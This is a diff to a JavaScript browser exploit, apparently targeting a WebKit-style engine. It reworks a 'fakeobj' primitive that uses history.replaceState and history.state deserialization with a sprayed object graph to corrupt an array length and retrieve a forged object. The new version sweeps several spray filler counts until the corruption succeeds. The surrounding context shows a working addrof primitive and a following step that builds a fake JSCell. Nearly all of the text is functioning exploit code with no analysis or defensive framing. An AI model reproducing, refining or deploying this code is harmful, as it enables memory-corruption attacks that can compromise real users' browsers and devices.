@@ -421,73 +421,75 @@ var arw = {
     if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
     logger.info('addrof works !!');
 
-    // === SSV-BASED FAKEOBJ (BigInt + fillers required, butterfly scan) ===
+    // === SSV-BASED FAKEOBJ (sweep filler counts to find working corruption) ===
     function fakeobj(addr) {
-      logger.debug('fakeobj: building SSV graph...');
-      var crafted = new Array(0x10000);
-      var spray = new Array(crafted.length - 3);
-      var i = 0;
-      spray[i++] = BigInt(1);
-      spray[i++] = new ArrayBuffer(0x100000);
-      spray[i++] = new ArrayBuffer(0x100000);
-      for (; i < spray.length; i++) spray[i] = {};
-      crafted[0] = spray;
-      crafted[1] = {};
-      crafted[2] = crafted;
-      crafted[crafted.length - 6] = -64000;
+      var COUNTS = [65530, 40000, 20000, 10000, 5000, 2000];
+      for (var ci = 0; ci < COUNTS.length; ci++) {
+        var count = COUNTS[ci];
+        logger.debug('fakeobj: trying ' + count + ' fillers...');
+        var crafted = new Array(0x10000);
+        var spray = new Array(count + 3);
+        var i = 0;
+        spray[i++] = BigInt(1);
+        spray[i++] = new ArrayBuffer(0x100000);
+        spray[i++] = new ArrayBuffer(0x100000);
+        for (; i < spray.length; i++) spray[i] = {};
+        crafted[0] = spray;
+        crafted[1] = {};
+        crafted[2] = crafted;
+        crafted[crafted.length - 6] = -64000;
 
-      var v1 = new Uint32Array(spray[1]);
-      var v2 = new Uint32Array(spray[2]);
-      for (var j = 0; j < v1.length; j += 2) {
-        v1[j] = addr.lo;
-        v1[j + 1] = addr.hi;
-      }
-      v2.set(v1);
-      v1 = null; v2 = null;
+        var v1 = new Uint32Array(spray[1]);
+        var v2 = new Uint32Array(spray[2]);
+        for (var j = 0; j < v1.length; j += 2) {
+          v1[j] = addr.lo;
+          v1[j + 1] = addr.hi;
+        }
+        v2.set(v1);
+        v1 = null; v2 = null;
 
-      logger.debug('fakeobj: replaceState (' + spray.length + ' spray elements)...');
-      history.replaceState(crafted, '');
+        history.replaceState(crafted, '');
+        var corrupted = null;
+        try {
+          corrupted = history.state;
+        } catch (e) {
+          logger.debug('fakeobj: ' + count + ' -> deserialize error');
+          history.replaceState(null, '');
+          for (i = 0; i < spray.length; i++) spray[i] = null;
+          spray = null; crafted = null;
+          continue;
+        }
 
-      var corrupted;
-      try {
-        corrupted = history.state;
-      } catch (e) {
-        history.replaceState(null, '');
-        throw new Error('fakeobj: deserialize error: ' + e.message);
-      }
+        var len = corrupted.length;
+        logger.debug('fakeobj: ' + count + ' -> len=' + len);
 
-      var len = corrupted.length;
-      logger.debug('fakeobj: len=' + len + ' (want > 65536)');
+        if (len > 0x10000) {
+          logger.info('fakeobj: corruption with ' + count + ' fillers! len=' + len);
+          var fake = null;
+          var scanEnd = Math.min(len, 0x10000 + 500);
+          for (var idx = 2; idx < scanEnd; idx++) {
+            try {
+              var val = corrupted[idx];
+              if (val !== undefined && val !== null && typeof val === 'object' && !Array.isArray(val)) {
+                fake = val;
+                logger.debug('fakeobj: object at index ' + idx);
+                break;
+              }
+            } catch (e) {}
+          }
+          history.replaceState(null, '');
+          for (i = 0; i < spray.length; i++) spray[i] = null;
+          if (fake !== null) return fake;
+          logger.warn('fakeobj: corruption fired but no object found');
+          corrupted = null; spray = null; crafted = null;
+          continue;
+        }
 
-      if (len <= 0x10000) {
         history.replaceState(null, '');
         for (i = 0; i < spray.length; i++) spray[i] = null;
-        throw new Error('fakeobj: length not corrupted (' + len + ')');
+        corrupted = null; spray = null; crafted = null;
       }
-
-      logger.info('fakeobj: length corrupted to ' + len + '! Scanning...');
-
-      var fake = null;
-      var scanEnd = Math.min(len, 0x10000 + 500);
-      for (var idx = 2; idx < scanEnd; idx++) {
-        try {
-          var val = corrupted[idx];
-          if (val !== undefined && val !== null && typeof val === 'object' && !Array.isArray(val)) {
-            fake = val;
-            logger.debug('fakeobj: found object at index ' + idx);
-            break;
-          }
-        } catch (e) {}
-      }
-
-      history.replaceState(null, '');
-      for (i = 0; i < spray.length; i++) spray[i] = null;
-      spray.length = 0; crafted[0] = null;
-
-      if (fake === null) {
-        throw new Error('fakeobj: no object in butterfly (scanned ' + (scanEnd - 2) + ' slots)');
-      }
-      return fake;
+      throw new Error('fakeobj: all ' + COUNTS.length + ' filler counts tried');
     }
 
     // === BUILD FAKE JSCELL ===
